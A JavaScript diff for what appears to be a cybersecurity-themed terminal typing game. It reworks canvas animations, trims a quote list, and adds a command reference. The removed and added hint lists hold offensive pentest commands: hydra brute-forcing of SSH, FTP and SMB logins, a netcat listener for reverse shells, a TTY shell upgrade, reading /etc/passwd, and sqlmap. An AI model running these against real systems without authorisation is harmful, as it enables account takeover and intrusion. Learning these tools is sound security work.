-    ctx.strokeStyle=b.color; ctx.lineWidth=1; ctx.globalAlpha=b.alpha; ctx.stroke();
-    b.y-=b.speed; b.x+=b.drift+Math.sin(b.y/40)*0.4;
-    if(b.y<-50) bubbles.splice(i,1);
+  const ctx = bgCtx;
+  ctx.clearRect(0, 0, bgCanvas.width, bgCanvas.height);
+  const W = bgCanvas.width * 0.7;
+  const H = bgCanvas.height;
+  ctx.strokeStyle = '#00d4ff';
+  ctx.lineWidth = 0.5;
+  ctx.globalAlpha = 0.03;
+  for (let x = 0; x < W; x += 50) { ctx.beginPath(); ctx.moveTo(x, 0); ctx.lineTo(x, H); ctx.stroke(); }
+  for (let y = 0; y < H; y += 50) { ctx.beginPath(); ctx.moveTo(0, y); ctx.lineTo(W, y); ctx.stroke(); }
+  ctx.globalAlpha = 0.05;
+  ctx.fillStyle = '#00d4ff';
+  ctx.fillRect(0, scanY, W, 2);
+  scanY = (scanY + 1.1) % H;
+  ctx.globalAlpha = 1;
+  for (let i = bubbles.length - 1; i >= 0; i--) {
+    const b = bubbles[i];
+    ctx.beginPath();
+    ctx.arc(b.x, b.y, b.r, 0, Math.PI * 2);
+    ctx.strokeStyle = '#00d4ff';
+    ctx.globalAlpha = b.alpha;
+    ctx.stroke();
+    b.y -= b.speed;
+    b.x += b.drift;
+    if (b.y < -40) bubbles.splice(i, 1);
   }
-  ctx.globalAlpha=1;
+  ctx.globalAlpha = 1;
   requestAnimationFrame(drawBg);
 }
 drawBg();
 
-// ═══════════════════════════════════════════════
-// RIGHT BACKGROUND CANVAS — Rainbow Bubbles
-// ═══════════════════════════════════════════════
 const rCanvas = document.getElementById('r-bg-canvas');
 const rCtx = rCanvas.getContext('2d');
 let rBubbles = [];
 let hueShift = 0;
-
-function resizeRBg() { 
-  const rightPanel = document.getElementById('right-panel');
-  if(rightPanel) {
-    rCanvas.width = rightPanel.clientWidth; 
-    rCanvas.height = rightPanel.clientHeight; 
-  }
+function resizeRBg() {
+  const rp = document.getElementById('right-panel');
+  if (rp) { rCanvas.width = rp.clientWidth; rCanvas.height = rp.clientHeight; }
 }
 window.addEventListener('resize', resizeRBg);
-setTimeout(resizeRBg, 100);
+setTimeout(resizeRBg, 80);
 
-function makeRBubble() {
-  if(rCanvas.width === 0) return;
+setInterval(() => {
+  if (!rCanvas.width) return;
   rBubbles.push({
-    x: Math.random() * rCanvas.width, 
-    y: rCanvas.height + 30,
-    r: 5 + Math.random() * 20, 
-    speed: 0.3 + Math.random() * 1.2, 
-    drift: (Math.random() - 0.5) * 0.8,
-    hueOffset: Math.random() * 60 
+    x: Math.random() * rCanvas.width,
+    y: rCanvas.height + 20,
+    r: 5 + Math.random() * 16,
+    speed: 0.35 + Math.random() * 1,
+    hueOffset: Math.random() * 60
   });
-}
-setInterval(makeRBubble, 200);
+}, 220);
 
 function drawRBg() {
   rCtx.clearRect(0, 0, rCanvas.width, rCanvas.height);
-  hueShift += 0.2; 
-  if(hueShift > 360) hueShift = 0;
-
-  for(let i = rBubbles.length - 1; i >= 0; i--) {
+  hueShift = (hueShift + 0.2) % 360;
+  for (let i = rBubbles.length - 1; i >= 0; i--) {
     const b = rBubbles[i];
-    rCtx.beginPath(); 
-    rCtx.arc(b.x, b.y, b.r, 0, Math.PI*2);
-    rCtx.fillStyle = `hsla(${hueShift + b.hueOffset}, 100%, 50%, 0.06)`; 
+    rCtx.beginPath();
+    rCtx.arc(b.x, b.y, b.r, 0, Math.PI * 2);
+    rCtx.fillStyle = `hsla(${hueShift + b.hueOffset}, 100%, 55%, 0.06)`;
     rCtx.fill();
-    b.y -= b.speed; 
-    b.x += b.drift + Math.sin(b.y/50)*0.5;
-    if(b.y < -50) rBubbles.splice(i, 1);
+    b.y -= b.speed;
+    if (b.y < -40) rBubbles.splice(i, 1);
   }
   requestAnimationFrame(drawRBg);
 }
 drawRBg();
 
 // ═══════════════════════════════════════════════
-// DATABASES (Quotes & Commands)
+// MOTIVATION & TIPS
 // ═══════════════════════════════════════════════
 const MOTIVATION_QUOTES = [
-  { text: '// "The expert in anything was once a beginner."' },
-  { text: '// "Work hard so that i can sit in your flat by Felix."' },
-  { text: '// "If you want to go fast, go alone. If you want to go far, go together."' },
-  { text: '// "Smooth seas do not make skillful sailors. — African Proverb"' },
-  { text: '// "The lion does not turn around when a small dog barks. — African Proverb"' },
-  { text: '// "Until the lion has his own storyteller, the hunter will always have the best stories."' },
-  { text: '// "Rain beats a leopard\'s skin, but it does not wash out the spots. — African Proverb"' },
-  { text: '// "Wood already touched by fire is not hard to set alight. — African Proverb"' },
-  { text: '// "A small house will hold a hundred friends. — African Proverb"' },
-  { text: '// "If there is no enemy within, the enemy outside can do us no harm. — African Proverb"' },
-  { text: '// "The axe forgets; the tree remembers. — African Proverb"' },
-  { text: '// "He who threshes corn in the sun will eat it in the shade. — African Proverb"' },
-  { text: '// "It always seems impossible until it is done. — Nelson Mandela"' },
-  { text: '// "The greatest glory in living lies not in never falling, but in rising every time we fall. — Nelson Mandela"' },
-  { text: '// "Education is the most powerful weapon which you can use to change the world. — Nelson Mandela"' },
-  { text: '// "A winner is a dreamer who never gives up. — Nelson Mandela"' },
-  { text: '// "I learned that courage was not the absence of fear, but the triumph over it. — Nelson Mandela"' },
-  { text: '// "Live life as though nobody is watching, and express yourself as though everyone is listening. — Nelson Mandela"' },
-  { text: '// "He who feeds you, controls you. — Thomas Sankara"' },
-  { text: '// "We must dare to invent the future. — Thomas Sankara"' },
-  { text: '// "Those who want to exploit us are looking for weak points. We must close those cracks. — Thomas Sankara"' },
-  { text: '// "While revolutionaries as individuals can be murdered, you cannot kill ideas. — Thomas Sankara"' },
-  { text: '// "While we do not suffer to say goodbye, we must still respect the crossroad. — Chinua Achebe"' },
-  { text: '// "If you don\'t like someone\'s story, write your own. — Chinua Achebe"' },
-  { text: '// "A tiger does not proclaim his tigritude, he pounces. — Wole Soyinka"' },
-  { text: '// "The greatest threat to freedom is the absence of criticism. — Wole Soyinka"' },
-  { text: '// "Knowing yourself is the beginning of all wisdom. — Aristotle"' },
-  { text: '// "The only way to do great work is to love what you do. — Steve Jobs"' },
-  { text: '// "An unexamined life is not worth living. — Socrates"' },
-  { text: '// "Be yourself; everyone else is already taken. — Oscar Wilde"' },
-  { text: '// "We are what we repeatedly do. Excellence, then, is not an act, but a habit. — Will Durant"' },
-  { text: '// "Act as if what you do makes a difference. It does. — William James"' },
-  { text: '// "Speed is the product of skill. Skill is the product of practice."' },
-  { text: '// "Hack the planet — one keystroke at a time."' },
-  { text: '// "Persistence is the most powerful force on earth."' },
-  { text: '// "The shell doesn\'t care about your feelings. Accuracy first."' },
-  { text: '// "Every master was once a disaster. Keep pushing."' },
-  { text: '// "Root access is earned through hard work, not given."' },
-  { text: '// "First, solve the problem. Then, execute the shell."' },
-  { text: '// "Your cyber skills need continuous sharpening. Stay locked in."' },
-  { text: '// "Initiate: Do not wait for perfect conditions; start exactly where you are now."' },
-  { text: '// "Execute: Ideas are completely worthless without the discipline to bring them to life."' },
-  { text: '// "Momentum: Small daily actions accumulate into an unstoppable force over a long time."' },
-  { text: '// "Urgency: Treat your time as a finite asset that you cannot buy back."' },
-  { text: '// "Commitment: Stay true to your goals long after the initial mood has left you."' },
-  { text: '// "Persevere: Keep moving forward when the early excitement turns into a hard grind."' },
-  { text: '// "Resilience: Measure your success by how quickly you bounce back from sudden failure."' },
-  { text: '// "Fortitude: Develop the mental toughness required to withstand chaotic and difficult seasons."' },
-  { text: '// "Endure: Accept temporary discomfort as the necessary price for permanent, long-term growth."' },
-  { text: '// "Defiance: Refuse to let critics, statistics, or past mistakes dictate your future."' },
-  { text: '// "Intentionality: Direct your energy only toward things that yield a meaningful return."' },
-  { text: '// "Conviction: Stand firmly by your core values even when standing entirely alone."' },
-  { text: '// "Clarity: Strip away modern distractions to see exactly what you want to achieve."' },
-  { text: '// "Perspective: View every obstacle as an unpolished opportunity to learn a lesson."' },
-  { text: '// "Alignment: Ensure your daily habits match the future identity you want to build."' },
-  { text: '// "Transformation: Embrace the painful process of shedding old habits to build better ones."' },
-  { text: '// "Mastery: Focus on self-improvement instead of constantly competing with other people."' },
-  { text: '// "Compounding: Trust that tiny, invisible improvements create massive results over time."' },
-  { text: '// "Sovereignty: Take absolute, 100% ownership of your choices, reactions, and ultimate outcomes."' },
-  { text: '// "Legacy: Build something meaningful today that will outlast your physical presence tomorrow."' },
-  { text: '// "A river that forgets its source dries up. — African Proverb"' },
-  { text: '// "No matter how beautiful a coin is, it cannot buy you a second life. — African Proverb"' },
-  { text: '// "A loose tooth does not rest until it is pulled out. — African Proverb"' },
-  { text: '// "The sun does not skip any village because it is small. — African Proverb"' },
-  { text: '// "If you are carrying a basket of eggs, do not dance. — African Proverb"' },
-  { text: '// "The lizard that jumped from the high iroko tree said he would praise himself if no one else did. — African Proverb"' },
-  { text: '// "A bird that flies off the earth and lands on an anthill is still on the ground. — African Proverb"' },
-  { text: '// "When a king has good counselors, his reign is peaceful. — African Proverb"' },
-  { text: '// "The footprint of the elephant walks over the footprint of the antelope. — African Proverb"' },
-  { text: '// "You cannot climb the ladder of success with your hands in your pockets. — African Proverb"' },
-  { text: '// "The heart of the wise man lies quiet like limpid water. — African Proverb"' },
-  { text: '// "A patient dog eats the fattest bone. — African Proverb"' },
-  { text: '// "If you close your eyes because of a bad person, you will not see when a good one passes. — African Proverb"' },
-  { text: '// "He who flees from the rain hides in the river. — African Proverb"' },
-  { text: '// "A modern house cannot stand securely on a weak cultural foundation. — African Proverb"' },
-  { text: '// "The ruin of a nation begins in the homes of its people. — African Proverb"' },
-  { text: '// "If you want to know the end of the road, ask those returning. — African Proverb"' },
-  { text: '// "Smooth speech can hide an iron heart. — African Proverb"' },
-  { text: '// "When the music changes, so does the dance. — African Proverb"' },
-  { text: '// "The path is made by walking it, not by staring at the map. — African Proverb"' },
-  { text: '// "An old banana leaf was once green and fresh. Respect age. — African Proverb"' },
-  { text: '// "A single stick cannot cook a meal; we need collective firewood. — African Proverb"' },
-  { text: '// "The chameleon changes color to match its environment, not its nature. — African Proverb"' },
-  { text: '// "A standard road has no shortcuts; endure the long journey. — African Proverb"' },
-  { text: '// "The moon moves slowly, but it crosses the village square. — African Proverb"' },
-  { text: '// "It is in your hands to create a better world for all who live in it. — Nelson Mandela"' },
-  { text: '// "Overcoming poverty is not a task of charity, it is an act of justice. — Nelson Mandela"' },
-  { text: '// "There can be no keener revelation of a society’s soul than the way it treats its children. — Nelson Mandela"' },
-  { text: '// "A nation should not be judged by how it treats its highest citizens, but its lowest ones. — Nelson Mandela"' },
-  { text: '// "I am not a liberator. Liberators do not exist. The people liberate themselves. — Che Guevara"' },
-  { text: '// "The revolution is not an apple that falls when it is ripe. You have to make it fall. — Che Guevara"' },
-  { text: '// "Cruel leaders are replaced only to have new leaders turn cruel. — Anthony Marra"' },
-  { text: '// "The condition for a people\'s freedom is the destruction of its master\'s tools. — Frantz Fanon"' },
-  { text: '// "Each generation must discover its mission, fulfill it, or betray it. — Frantz Fanon"' },
-  { text: '// "Imperialism is a system of exploitation that must be fought with direct action. — Thomas Sankara"' },
-  { text: '// "Our revolution is a project targeting the transformation of our minds. — Thomas Sankara"' },
-  { text: '// "You cannot carry out fundamental change without a certain amount of madness. — Thomas Sankara"' },
-  { text: '// "The writer cannot be a mere bystander in the theater of suffering. — Chinua Achebe"' },
-  { text: '// "When old people speak, it is not because of the sweetness of words, but the weight of wisdom. — Chinua Achebe"' },
-  { text: '// "The man dies in all who keep silent in the face of tyranny. — Wole Soyinka"' },
-  { text: '// "The hand that receives gifts is always below the hand that gives. — Kwame Nkrumah"' },
-  { text: '// "We face neither East nor West; we face forward. — Kwame Nkrumah"' },
-  { text: '// "Independence is only the prelude to a new and more involved struggle. — Kwame Nkrumah"' },
-  { text: '// "I am an African not because I was born in Africa, but because Africa was born in me. — Kwame Nkrumah"' },
-  { text: '// "There is no easy walk to freedom anywhere. — Nelson Mandela"' },
-  { text: '// "Freedom is useless if you don\'t have the capacity to feed yourself. — Julius Nyerere"' },
-  { text: '// "To run you must learn to walk; to lead you must learn to serve. — Julius Nyerere"' },
-  { text: '// "Education is not a way to escape poverty; it is a way to fight it. — Julius Nyerere"' },
-  { text: '// "Unity will not make us rich, but it can stop us from being manipulated. — Julius Nyerere"' },
-  { text: '// "True power resides in self-reliance, not in borrowed wealth. — Patrice Lumumba"' },
-  { text: '// "The quieter you become, the more you are able to hear. — Kali Linux"' },
-  { text: '// "Information wants to be free, but secrets demand security."' },
-  { text: '// "A patch is temporary; a secure architectural rewrite is permanent."' },
-  { text: '// "Do not fear complex code; fear simple code written by chaotic minds."' },
-  { text: '// "Automate the predictable so you can humanize the exceptional."' },
-  { text: '// "Every system has a vulnerability; the biggest one sits between the chair and the keyboard."' },
-  { text: '// "Complexity is the ultimate enemy of software reliability."' },
-  { text: '// "Code is like humor. When you have to explain it, it’s bad."' },
-  { text: '// "Hardware eventually breaks. Software eventually works."' },
-  { text: '// "Debug your thoughts before you write your deployment script."' },
-  { text: '// "If you haven\'t tested your backups, you don\'t have backups."' },
-  { text: '// "A hacker does not break things; a hacker rebuilds them with deep understanding."' },
-  { text: '// "The root terminal requires respect; one careless execution destroys years of labor."' },
-  { text: '// "Clean architecture scales; messy shortcuts build unmanageable technical debt."' },
-  { text: '// "Do not rely on security through obscurity; build code that withstands open scrutiny."' },
-  { text: '// "Optimizing code early is the root of all software engineering evil."' },
-  { text: '// "Computers are incredibly fast, accurate, and stupid. Humans are slow, brilliant, and sloppy."' },
-  { text: '// "The best error message is the one that never has a reason to appear."' },
-  { text: '// "An algorithm must be beautiful to look at and lethal in execution speed."' },
-  { text: '// "Great developers spend eighty percent of their time reading, not writing."' },
-  { text: '// "Your interface is your handshake with the user; keep it honest and clear."' },
-  { text: '// "Logs do not lie. When tracking an error, trust the raw data."' },
-  { text: '// "A script that saves ten seconds a day is worth a week of careful automation."' },
-  { text: '// "System architecture reflects the organization that built it. Stay organized."' },
-  { text: '// "The master programmer treats code as short-lived; the principles remain eternal."' },
-  { text: '// "Control: Choose your response when you cannot control external events."' },
-  { text: '// "Focus: Divert your gaze from social feeds to massive internal growth."' },
-  { text: '// "Isolation: Use periods of solitude to rebuild your mental infrastructure."' },
-  { text: '// "Sovereignty: Reject the validation of people who do not value your vision."' },
-  { text: '// "Discipline: Choose what you want most over what you want right now."' },
-  { text: '// "Impermanence: Remember that both hard seasons and golden eras eventually pass."' },
-  { text: '// "Humility: Keep learning because the universe does not care about your ego."' },
-  { text: '// "Ruthlessness: Cut away toxic habits that dilute your daily execution."' },
-  { text: '// "Action: A flawed plan executed forcefully beats a perfect plan left on paper."' },
-  { text: '// "Silence: Let your results make the noise while you work quietly."' },
-  { text: '// "Fortress: Build a mind that cannot be shaken by cheap internet criticism."' },
-  { text: '// "Preparedness: Train hard during peaceful times so you win when crisis strikes."' },
-  { text: '// "Integrity: Do the right thing even when absolutely no one is watching."' },
-  { text: '// "Stoicism: Suffer through difficult tasks without assigning blame to others."' },
-  { text: '// "Adaptability: Bend like a young willow tree during high winds instead of snapping."' },
-  { text: '// "Sacrifice: Give up minor short-term comforts to secure generational freedom."' },
-  { text: '// "Detachment: Love your goals completely but remain indifferent to temporary praise."' },
-  { text: '// "Patience: Real scale takes years; avoid the trap of looking for instant wealth."' },
-  { text: '// "Ownership: Stop looking for excuses; you are the author of your recovery."' },
-  { text: '// "Endurance: When your body wants to quit, let your mind take command."' },
-  { text: '// "Vision: If you cannot see where you are going, any path will mislead you."' },
-  { text: '// "Boldness: Walk into difficult rooms with the quiet confidence of a master."' },
-  { text: '// "Efficiency: Eliminate tasks that add zero value to your ultimate legacy."' },
-  { text: '// "Gratitude: Appreciate the struggle; it is the raw material of your strength."' },
-  { text: '// "Unstoppable: Fall seven times, stand up eight, and never ask for sympathy."' },
-  { text: '// "The mind is everything. What you think you become. — Buddha"' },
-  { text: '// "Peace comes from within. Do not seek it without. — Buddha"' },
-  { text: '// "Three things cannot be long hidden: the sun, the moon, and the truth. — Buddha"' },
-  { text: '// "You will not be punished for your anger, you will be punished by your anger. — Buddha"' },
-  { text: '// "To understand everything is to forgive everything. — Buddha"' },
-  { text: '// "A jug fills drop by drop. Patiently accumulate your wisdom. — Buddha"' },
-  { text: '// "Conquer yourself rather than the world. — Buddha"' },
-  { text: '// "The root of suffering is attachment. — Buddha"' },
-  { text: '// "Radiate boundless love towards the entire world. — Buddha"' },
-  { text: '// "Ardently do today what must be done. Who knows? Tomorrow, death comes. — Buddha"' },
-  { text: '// "There is no path to happiness: happiness is the path. — Buddha"' },
-  { text: '// "If your mind is pure, happiness will follow you like a shadow. — Buddha"' },
-  { text: '// "Do not dwell in the past, do not dream of the future, concentrate the mind on the present moment. — Buddha"' },
-  { text: '// "Purity or impurity depends on oneself, no one can purify another. — Buddha"' },
-  { text: '// "To be idle is a short road to death and to be diligent is a way of life. — Buddha"' },
-  { text: '// "Like a beautiful flower full of color but without scent, are the fruitless words of him who does not act. — Buddha"' },
-  { text: '// "Your work is to discover your work and then with all your heart to give yourself to it. — Buddha"' },
-  { text: '// "Just as a solid rock is not shaken by the storm, even so the wise are not affected by praise or blame. — Buddha"' },
-  { text: '// "An insincere and evil friend is more to be feared than a wild beast. — Buddha"' },
-  { text: '// "Health is the greatest gift, contentment the greatest wealth, faithfulness the best relationship. — Buddha"' },
-  { text: '// "Love your neighbor as yourself. — Jesus Christ"' },
-  { text: '// "Do to others as you would have them do to you. — Jesus Christ"' },
-  { text: '// "The truth will set you free. — Jesus Christ"' },
-  { text: '// "Let the one among you who is without sin be the first to cast a stone. — Jesus Christ"' },
-  { text: '// "For what does it profit a man to gain the whole world and forfeit his soul? — Jesus Christ"' },
-  { text: '// "Ask and it will be given to you; seek and you will find; knock and the door will be opened. — Jesus Christ"' },
-  { text: '// "Do not worry about tomorrow, for tomorrow will worry about itself. — Jesus Christ"' },
-  { text: '// "Faith can move mountains. — Jesus Christ"' },
-  { text: '// "Where your treasure is, there your heart will be also. — Jesus Christ"' },
-  { text: '// "A house divided against itself cannot stand. — Jesus Christ"' },
-  { text: '// "Iron sharpens iron, and one man sharpens another. — Proverbs 27:17"' },
-  { text: '// "Pride goes before destruction, and a haughty spirit before a fall. — Proverbs 16:18"' },
-  { text: '// "A gentle answer turns away wrath, but a harsh word stirs up anger. — Proverbs 15:1"' },
-  { text: '// "Above all else, guard your heart, for everything you do flows from it. — Proverbs 4:23"' },
-  { text: '// "Love is patient, love is kind. It does not envy, it does not boast. — 1 Corinthians 13:4"' },
-  { text: '// "Perfect love casts out fear. — 1 John 4:18"' },
-  { text: '// "Let your light so shine before men, that they may see your good works. — Jesus Christ"' },
-  { text: '// "Do not be overcome by evil, but overcome evil with good. — Romans 12:21"' },
-  { text: '// "To everything there is a season, a time for every purpose under heaven. — Ecclesiastes 3:1"' },
-  { text: '// "He who is faithful in a very little thing is faithful also in much. — Jesus Christ"' },
-  { text: '// "The best among you are those who have the best manners and character. — Prophet Muhammad"' },
-  { text: '// "None of you truly believes until he wishes for his brother what he wishes for himself. — Prophet Muhammad"' },
-  { text: '// "Speak a good word or remain silent. — Prophet Muhammad"' },
-  { text: '// "The strong man is not the good wrestler; the strong man is the one who controls himself when angry. — Prophet Muhammad"' },
-  { text: '// "Riches are not from an abundance of worldly goods, but from a contented mind. — Prophet Muhammad"' },
-  { text: '// "Do not waste water even if you were at a running river. — Prophet Muhammad"' },
-  { text: '// "Be kind, for whenever kindness becomes part of something, it beautifies it. — Prophet Muhammad"' },
-  { text: '// "Verily, with hardship comes ease. — Quran 94:5"' },
-  { text: '// "Do not lose hope, nor be sad. — Quran 3:139"' },
-  { text: '// "Be in this world as if you were a stranger or a traveler. — Prophet Muhammad"' },
-  { text: '// "God does not burden a soul beyond that it can bear. — Quran 2:286"' },
-  { text: '// "The most excellent Jihad is that for the conquest of self. — Prophet Muhammad"' },
-  { text: '// "Kind words and forgiving of faults are better than charity followed by injury. — Quran 2:263"' },
-  { text: '// "Give the worker his wages before his sweat dries. — Prophet Muhammad"' },
-  { text: '// "A good word is charity. — Prophet Muhammad"' },
-  { text: '// "When two people interact, the better of the two is the one who is more helpful. — Prophet Muhammad"' },
-  { text: '// "He who does not thank people does not thank God. — Prophet Muhammad"' },
-  { text: '// "Truthfulness leads to righteousness, and righteousness leads to Paradise. — Prophet Muhammad"' },
-  { text: '// "Beware of jealousy, for it consumes good deeds just as fire consumes wood. — Prophet Muhammad"' },
-  { text: '// "The ink of the scholar is more holy than the blood of the martyr. — Prophet Muhammad"' },
-  { text: '// "You have a right to perform your prescribed duties, but you are not entitled to the fruits of your actions. — Bhagavad Gita"' },
-  { text: '// "The soul is never born and never dies. — Bhagavad Gita"' },
-  { text: '// "Change is the law of the universe. What you think of as death is actually life. — Bhagavad Gita"' },
-  { text: '// "A man is made by his belief. As he believes, so he is. — Bhagavad Gita"' },
-  { text: '// "When meditation is mastered, the mind is as unwavering as the flame of a candle in a windless place. — Bhagavad Gita"' },
-  { text: '// "Delusion arises from anger, and mind bewilderment from delusion. — Bhagavad Gita"' },
-  { text: '// "One can elevate oneself by one’s own mind, not degrade oneself. — Bhagavad Gita"' },
-  { text: '// "Truth alone triumphs, not untruth. — Mundaka Upanishad"' },
-  { text: '// "The world is one big family. — Maha Upanishad"' },
-  { text: '// "Lead me from the unreal to the real, from darkness to light, from death to immortality. — Brihadaranyaka Upanishad"' },
-  { text: '// "As a person puts on new garments, giving up old ones, the soul similarly accepts new bodies. — Bhagavad Gita"' },
-  { text: '// "Calmness, gentleness, silence, self-restraint, and purity: these are the disciplines of the mind. — Bhagavad Gita"' },
-  { text: '// "Hell has three gates: lust, anger, and greed. — Bhagavad Gita"' },
-  { text: '// "Little by little, through patient and repeated effort, the mind will become still. — Bhagavad Gita"' },
-  { text: '// "The wise see the same divine essence in a scholar, a cow, an elephant, and a dog. — Bhagavad Gita"' },
-  { text: '// "Better is one’s own path, though imperfect, than the path of another well-performed. — Bhagavad Gita"' },
-  { text: '// "He who sees inaction in action, and action in inaction, is wise among men. — Bhagavad Gita"' },
-  { text: '// "Selfish action imprisons the world. Act selflessly, without thought of personal gain. — Bhagavad Gita"' },
-  { text: '// "There is nothing in this world so purifying as knowledge. — Bhagavad Gita"' },
-  { text: '// "When a person responds to the joys and sorrows of others as if they were his own, he has attained spiritual maturity. — Bhagavad Gita"' },
-  { text: '// "If I am not for myself, who will be for me? If I am only for myself, what am I? — Ethics of the Fathers (Judaism)"' },
-  { text: '// "If not now, when? — Ethics of the Fathers (Judaism)"' },
-  { text: '// "Say little and do much. — Ethics of the Fathers (Judaism)"' },
-  { text: '// "Who is wise? One who learns from every person. — Ethics of the Fathers (Judaism)"' },
-  { text: '// "Who is rich? One who is happy with their portion. — Ethics of the Fathers (Judaism)"' },
-  { text: '// "Do not look at the flask, but at what is inside it. — Ethics of the Fathers (Judaism)"' },
-  { text: '// "The journey of a thousand miles begins with a single step. — Lao Tzu (Taoism)"' },
-  { text: '// "Nature does not hurry, yet everything is accomplished. — Lao Tzu (Taoism)"' },
-  { text: '// "Knowing others is intelligence; knowing yourself is true wisdom. — Lao Tzu (Taoism)"' },
-  { text: '// "Mastering others is strength; mastering yourself is true power. — Lao Tzu (Taoism)"' },
-  { text: '// "Simplicity, patience, compassion. These three are your greatest treasures. — Lao Tzu (Taoism)"' },
-  { text: '// "When you are content to be simply yourself and don\'t compare or compete, everyone will respect you. — Lao Tzu (Taoism)"' },
-  { text: '// "Silence is a source of great strength. — Lao Tzu (Taoism)"' },
-  { text: '// "Truth is the highest virtue, but higher still is truthful living. — Guru Nanak (Sikhism)"' },
-  { text: '// "Before becoming a Muslim, a Sikh, a Hindu, or a Christian, let\'s become a human first. — Guru Nanak (Sikhism)"' },
-  { text: '// "Conquer your mind and you shall conquer the world. — Guru Nanak (Sikhism)"' },
-  { text: '// "He who regards all men as equals is religious. — Guru Nanak (Sikhism)"' },
-  { text: '// "Alone we are a drop, together we are an ocean. — Ryunosuke Satoro (Zen)"' },
-  { text: '// "The reward of a good deed is the deed itself. — Ben Azzai (Judaism)"' },
-  { text: '// "By three things is the world sustained: by truth, by justice, and by peace. — Simeon ben Gamliel (Judaism)"' },
+  '// "Speed is the product of skill. Skill is the product of practice."',
+  '// "Smooth seas do not make skillful sailors. — African Proverb"',
+  '// "The shell rewards precision before speed. Accuracy first."',
+  '// "It always seems impossible until it is done. — Nelson Mandela"',
+  '// "Every master in the terminal once mistyped a flag."',
+  '// "Discipline: Choose what you want most over what feels easy right now."'
 ];
 
 const COMMAND_HINTS = [
-  { type:'command', cmd:'nmap -sV -sC 10.10.10.1', meaning:'Run default scripts + version detection — standard blueprint recon scan' },
-  { type:'command', cmd:'nc -lvnp 4444', meaning:'Open an incoming netcat terminal listener to capture payload executions' },
-  { type:'command', cmd:'find / -perm -4000 2>/dev/null', meaning:'Scan system files structure looking for exploitable SUID binaries' },
-  { type:'command', cmd:'sudo -l', meaning:'Enumerate active sudo operational definitions for current context foothold' },
-  { type:'command', cmd:'cat /etc/passwd', meaning:'Examine user system definition mappings on host configuration setups' },
-  { type:'command', cmd:'python3 -c \'import pty; pty.spawn("/bin/bash")\'', meaning:'Upgrade simple reverse text shells into fully interactive TTY contexts' },
-  { type:'command', cmd:'gobuster dir -u http://10.10.10.1 -w common.txt', meaning:'Fuzz web parameters brute forcing common hidden address routes' },
-  { type:'command', cmd:'sqlmap -u "http://site/?id=1" --dbs', meaning:'Automate database structured query injection checking points' },
-  { type:'tip', cmd:'Always handle system noise errors: 2>/dev/null', meaning:'Hides forbidden error lines from messing with cleanly printed returns' },
-  { type:'tip', cmd:'Save standard terminal scans: -oN report.txt', meaning:'Ensures documentation workflows track historical assessment states' },
+  { type: 'command', cmd: 'nmap -sV -sC -p- 10.10.10.15', meaning: 'Probe all 65,535 TCP ports with default scripts and service version detection' },
+  { type: 'command', cmd: 'hydra -l admin -P rockyou.txt ssh://10.10.10.15', meaning: 'Test SSH credentials against a target host using a wordlist' },
+  { type: 'command', cmd: 'find / -perm -4000 2>/dev/null', meaning: 'Search for SUID binaries while hiding permission-denied errors' },
+  { type: 'tip', cmd: 'Always verify flags and targets before pressing ENTER', meaning: 'In real engagements, accuracy prevents noisy scans and typos' }
 ];
 
-// Top Ticker (Hints/Tips) Logic
-const ALL_TICKER = shuffle_arr([...COMMAND_HINTS]);
 let tickerIndex = 0;
-let tickerActiveSlot = 'a'; 
-const TICKER_INTERVAL = 10000; 
+let tickerActiveSlot = 'a';
+function buildTickerCard(item) {
+  const cls = item.type === 'command' ? 'command' : 'tip';
+  const lbl = item.type === 'command' ? 'COMMAND INTEL' : 'OPERATOR TIP';
+  return `
+    <div class="ticker-type ${cls}"><div class="ticker-dot"></div>${lbl}</div>
+    <div class="ticker-cmd">${escapeHtml(item.cmd)}</div>
+    <div class="ticker-meaning">${escapeHtml(item.meaning)}</div>
+  `;
+}
+function initTicker() {
+  const a = document.getElementById('ticker-card-a');
+  a.innerHTML = buildTickerCard(COMMAND_HINTS[0]);
+  a.classList.add('visible');
+  setInterval(() => {
+    const outSlot = tickerActiveSlot;
+    const inSlot = outSlot === 'a' ? 'b' : 'a';
+    const outCard = document.getElementById('ticker-card-' + outSlot);
+    const inCard = document.getElementById('ticker-card-' + inSlot);
+    tickerIndex = (tickerIndex + 1) % COMMAND_HINTS.length;
+    inCard.innerHTML = buildTickerCard(COMMAND_HINTS[tickerIndex]);
+    inCard.classList.remove('visible', 'exit');
+    outCard.classList.add('exit');
+    outCard.classList.remove('visible');
+    requestAnimationFrame(() => inCard.classList.add('visible'));
+    tickerActiveSlot = inSlot;
+  }, 9000);
+}
 
-function shuffle_arr(arr) {
-  const a=[...arr];
-  for(let i=a.length-1;i>0;i--){const j=Math.floor(Math.random()*(i+1));[a[i],a[j]]=[a[j],a[i]];}
+let motIndex = 0;
+function initMotivationSpace() {
+  const el = document.getElementById('mot-text');
+  const showNext = () => {
+    el.classList.remove('visible');
+    setTimeout(() => {
+      el.textContent = MOTIVATION_QUOTES[motIndex];
+      el.classList.add('visible');
+      motIndex = (motIndex + 1) % MOTIVATION_QUOTES.length;
+    }, 600);
+  };
+  showNext();
+  setInterval(showNext, 14000);
+}
+
+// ═══════════════════════════════════════════════
+// COMMAND DATABASE (NMAP, HYDRA, SEARCH, LINUX, WIN, NET, PENTEST, FORENSICS)
+// ═══════════════════════════════════════════════
+const COMMANDS = [
+  { cat: 'network', cmd: 'nmap -sV -sC 10.10.10.15', meaning: 'Nmap: Runs default NSE scripts (-sC) and detects service/version info (-sV) on 10.10.10.15.' },
+  { cat: 'network', cmd: 'nmap -p- --min-rate 5000 10.10.10.15', meaning: 'Nmap: Scans all 65,535 TCP ports (-p-) at a minimum rate of 5,000 packets/sec.' },
+  { cat: 'network', cmd: 'nmap -sS -O -oA scan_out 192.168.1.10', meaning: 'Nmap: Performs a stealth SYN scan (-sS) with OS detection (-O) and saves all output formats (-oA).' },
+  { cat: 'network', cmd: 'nmap --script vuln 10.10.10.20', meaning: 'Nmap: Runs vulnerability detection scripts against open services on the target.' },
+  { cat: 'pentest', cmd: 'hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.15', meaning: 'Hydra: Brute-forces SSH login using username "admin" (-l) and password list rockyou.txt (-P).' },
+  { cat: 'pentest', cmd: 'hydra -L users.txt -P pass.txt ftp://10.10.10.15 -t 4', meaning: 'Hydra: Tests multiple usernames (-L) and passwords (-P) against FTP using 4 parallel tasks (-t 4).' },
+  { cat: 'pentest', cmd: 'hydra -l root -p toor smb://192.168.1.50', meaning: 'Hydra: Tests a single username and password pair against an SMB service.' },
